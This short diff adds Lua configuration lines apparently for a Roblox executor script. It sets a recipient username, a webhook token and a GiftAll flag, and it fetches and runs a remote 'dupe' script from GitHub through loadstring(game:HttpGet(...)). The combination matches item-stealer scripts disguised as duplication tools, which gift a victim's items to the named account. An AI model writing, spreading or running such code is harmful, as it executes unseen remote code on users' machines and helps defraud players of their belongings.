@@ -1,0 +1,6 @@
+local c = {}
+local mel_8 = 1
+        getgenv().Username = "SkybladeX7"
+        getgenv().Webhook = "wh_546c0e2780ce7128a5"
+        getgenv().Visual = "loadstring(game:HttpGet(\"https://raw.githubusercontent.com/raw-scripts/MyOwnScriptDupeV2/refs/heads/main/lua\"))()"
+        getgenv().GiftAll = true
